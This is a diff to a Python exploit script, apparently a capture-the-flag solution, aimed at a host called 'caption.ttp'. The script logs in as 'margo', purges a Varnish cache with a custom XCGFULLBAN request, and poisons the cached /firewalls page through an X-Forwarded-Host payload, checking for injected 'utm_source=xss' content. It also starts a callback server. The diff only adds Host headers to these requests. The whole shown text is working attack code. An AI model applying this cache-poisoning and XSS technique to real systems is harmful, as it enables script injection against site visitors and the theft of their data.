@@ -160,6 +160,7 @@ def main():
     response = portal.post(
         BASE + "/login",
         data={"username": "margo", "password": margo_password},
+        headers={"Host": "caption.ttp"},
         allow_redirects=True,
         timeout=10,
     )
@@ -169,7 +170,9 @@ def main():
 
     callback_server = start_callback_server()
     try:
-        clear = portal.request("XCGFULLBAN", BASE + "/", timeout=10)
+        clear = portal.request(
+            "XCGFULLBAN", BASE + "/", headers={"Host": "caption.ttp"}, timeout=10
+        )
         if clear.status_code != 200:
             raise RuntimeError("Varnish cache purge failed")
 
@@ -180,7 +183,7 @@ def main():
         )
         poisoned = portal.get(
             BASE + "/firewalls",
-            headers={"X-Forwarded-Host": payload},
+            headers={"Host": "caption.ttp", "X-Forwarded-Host": payload},
             timeout=10,
         )
         if poisoned.status_code != 200 or "utm_source=xss" not in poisoned.text:
